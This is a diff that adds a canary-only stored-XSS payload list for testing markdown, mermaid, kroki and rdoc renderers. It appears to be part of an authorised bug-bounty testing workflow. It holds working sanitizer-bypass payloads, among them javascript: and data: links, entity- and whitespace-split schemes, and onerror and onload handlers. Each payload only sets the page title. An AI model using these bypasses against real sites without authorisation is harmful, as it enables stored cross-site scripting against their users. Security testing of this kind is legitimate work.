@@ -1,0 +1,49 @@
+# Canary-only stored-XSS payloads (markdown fields).
+# Replace __TOKEN__ with a unique run token per run, e.g. cbbx9f3a1c7d2e
+# (format: cbbx + 10 lowercase hex chars; see SKILL.md marker discipline).
+# Test SCHEME, ELEMENT-ALLOWLIST, DIAGRAM, and RDOC separately (st.4).
+# Record the test class per row in markdown.tsv. A scheme link is a stored
+# finding only when it executes on render without a click, unless the
+# program says otherwise; record click-required vs render-executed
+# explicitly. A renderer can block dangerous schemes while passing raw HTML,
+# or vice versa.
+# No exfiltration, no external fetch, no cookie/token access.
+# id: md-link-javascript
+[canary](javascript:document.title='__TOKEN__')
+# id: md-link-data-html
+[canary](data:text/html,<script>document.title='__TOKEN__'</script>)
+# id: md-link-entity-colon
+[canary](javascript&#58;document.title='__TOKEN__')
+# id: md-link-newline-protocol
+[canary](java
+script:document.title='__TOKEN__')
+# id: md-img-onerror-attr
+![canary](x" onerror="document.title='__TOKEN__')
+# id: md-raw-img-onerror
+<img src=x onerror="document.title='__TOKEN__'">
+# id: md-raw-svg-onload
+<svg onload="document.title='__TOKEN__'">
+# id: md-raw-iframe-src
+<iframe src="javascript:document.title='__TOKEN__'"></iframe>
+# id: md-link-vbscript
+[canary](vbscript:document.title='__TOKEN__')
+# id: md-img-javascript-src
+![canary](javascript:document.title='__TOKEN__')
+# id: md-link-javascript-mixedcase
+[canary](JaVaScRiPt:document.title='__TOKEN__')
+# id: md-link-entity-tab
+[canary](java&#x09;script:document.title='__TOKEN__')
+# id: md-kroki-plantuml
+```kroki
+plantuml
+@startuml
+:<script>document.title='__TOKEN__'</script>;
+@enduml
+```
+# id: md-mermaid-label
+```mermaid
+flowchart TD
+    A[<img src=x onerror="document.title='__TOKEN__'">] --> B
+```
+# id: md-rdoc-link-javascript
+link:javascript:document.title='__TOKEN__'
